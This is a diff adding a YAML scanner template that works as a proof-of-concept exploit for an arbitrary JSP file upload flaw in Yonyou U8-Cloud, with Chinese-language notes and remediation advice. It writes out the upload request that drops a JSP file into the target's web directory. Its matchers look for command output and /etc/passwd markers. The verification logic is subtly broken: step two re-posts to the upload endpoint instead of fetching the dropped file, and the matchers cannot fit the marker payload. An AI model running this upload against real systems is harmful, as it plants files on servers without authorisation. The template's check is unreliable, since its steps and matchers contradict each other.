@@ -1,0 +1,85 @@
+Id:
+VulnIde: 'vuln-Tss-0270-2'
+Name: '用友U8-Cloud 存在任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/linux/pages/upload.jsp'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      filename: dude.jsp
+    PostData: |-
+      <% out.println("dude");%>
+    Remark: '第一步：把脚本/文件写进 Web 目录（写请求，语料原文）'
+  - Method: POST
+    Url: '/linux/pages/upload.jsp'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      filename: dude.jsp
+    Remark: '第二步：访问刚写入的文件，检查脚本是否真的生效（判定只看这一步的响应）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+      root:x:0:0
+      www-data
+      nobody:
+      PHP Version
+      php.ini
+      allow_url_fopen
+      nt authority
+      volume serial number
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】# 用友U8-Cloud 存在任意文件上传漏洞
+
+  更新时间：2023-12-04
+
+  漏洞编号：
+
+  漏洞说明：
+
+  漏洞特征：
+
+  验证脚本：HTTP
+
+
+  POST /linux/pages/upload.jsp HTTP/1.1
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Connection: close
+  Content-Type: application/x-www-form-urlencoded
+  filename: dude.jsp
+
+  响应代码特征：200
+
+  响应内容特征：success
+
+  上传文件定位：/linux/dude.jsp
+
+  验证文件来源：公众号：渗透安全HackTwo
+  【判定依据（两步证据）】第一步把脚本/文件写进 Web 目录（文件名 `upload.jsp`），**第二步访问同一个文件**并检查响应里是否出现脚本生效/命令输出的特征（`uid=`/`gid=`/`PHP Version` 等）——只有第二步命中才说明写进去的东西真能执行，第一步返回成功并不等于可利用。
+  【副作用】会在目标上留下一个我们写入的文件（语料原文如此）；如需更保守，请把第一步的载荷换成只写一个无害标记文件。
+  【已知边界】第二步路径按语料原文；目标把上传目录设为不可解析时不命中。
+  【语料来源】xsssql（xsssql/aid-3775）
+Solution: |-
+  上传/写入接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；文件重命名后存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给后端）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
